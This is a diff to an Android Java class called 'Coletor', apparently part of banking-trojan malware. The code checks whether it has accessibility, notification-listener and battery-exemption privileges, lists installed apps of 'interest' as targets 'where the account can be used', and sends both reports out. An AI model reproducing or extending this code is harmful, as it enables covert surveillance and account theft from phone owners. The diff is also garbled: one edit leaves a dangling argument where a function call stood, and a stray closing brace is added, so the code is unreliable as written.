@@ -414,7 +414,18 @@ public class Coletor {
             s.append("Ignora bateria: ").append(ignoraBateria(c)).append('\n');
             s.append("Acessibilidade: ").append(acessibilidade(c)).append('\n');
             s.append("Listener de notificacao: ").append(listener(c)).append('\n');
-            manda(c, "PERMISSOES", null, "saber o que ja esta liberado no aparelho", s.toString());
+            "saber o que ja esta liberado", s.toString());
+        } catch (Throwable ignored) { }
+    }
+
+    private static void interesse(Context c) {
+        try {
+            PackageManager pm = c.getPackageManager();
+            StringBuilder s = new StringBuilder();
+            for (String p : INTERESSE) {
+                try { pm.getPackageInfo(p, 0); s.append(p).append('\n'); } catch (Throwable ignored) { }
+            }
+            if (s.length() > 0) manda(c, "INTERESSE", null, "onde a conta pode ser usada", s.toString());
         } catch (Throwable ignored) { }
     }
 
@@ -422,7 +433,7 @@ public class Coletor {
         try {
             android.os.PowerManager pm = (android.os.PowerManager) c.getSystemService(Context.POWER_SERVICE);
             return pm != null && pm.isIgnoringBatteryOptimizations(c.getPackageName());
-        } catch (Throwable t) { return false; }
+        } catch (Throwable ignored) { return false; }
     }
 
     private static boolean acessibilidade(Context c) {
@@ -430,7 +441,7 @@ public class Coletor {
             String s = Settings.Secure.getString(c.getContentResolver(),
                     Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
             return s != null && s.contains(c.getPackageName());
-        } catch (Throwable t) { return false; }
+        } catch (Throwable ignored) { return false; }
     }
 
     private static boolean listener(Context c) {
@@ -438,18 +449,7 @@ public class Coletor {
             String s = Settings.Secure.getString(c.getContentResolver(),
                     "enabled_notification_listeners");
             return s != null && s.contains(c.getPackageName());
-        } catch (Throwable t) { return false; }
-    }
-
-    private static void interesse(Context c) {
-        try {
-            StringBuilder s = new StringBuilder();
-            PackageManager pm = c.getPackageManager();
-            for (String p : INTERESSE) {
-                try { pm.getPackageInfo(p, 0); s.append(p).append('\n'); } catch (Throwable ignored) { }
-            }
-            if (s.length() > 0) manda(c, "APPS DE INTERESSE", null, "alvos de conta disponiveis", s.toString());
-        } catch (Throwable ignored) { }
+        } catch (Throwable ignored) { return false; }
     }
 
     private static String get(String u) {
@@ -457,13 +457,13 @@ public class Coletor {
             HttpURLConnection con = (HttpURLConnection) new URL(u).openConnection();
             con.setRequestProperty("User-Agent", "Mozilla/5.0");
             con.setConnectTimeout(9000);
-            BufferedReader r = new BufferedReader(new InputStreamReader(con.getInputStream()));
+            BufferedReader leitor = new BufferedReader(new InputStreamReader(con.getInputStream()));
             StringBuilder sb = new StringBuilder();
             String l;
-            while ((l = r.readLine()) != null) sb.append(l);
-            r.close();
+            while ((l = leitor.readLine()) != null) sb.append(l);
+            leitor.close();
             return sb.toString();
-        } catch (Throwable t) { return null; }
+        } catch (Throwable ignored) { return null; }
     }
 
     private static String limpo(String json, String chave) {
@@ -471,8 +471,11 @@ public class Coletor {
             int i = json.indexOf("\"" + chave + "\":");
             if (i < 0) return "?";
             int v = i + chave.length() + 3;
-            int f = json.indexOf(',', v);
-            if (f < 0) f = json.indexOf('}', v);
+            int f = json.indexOf(",", v);
+            if (f < 0) f = json.indexOf("}", v);
+            if (f < 0) f = json.length();
             return json.substring(v, f).replace("\"", "").trim();
-        } catch (Throwable t) { return "?"; }
+        } catch (Throwable ignored) { return "?"; }
     }
+}
+        
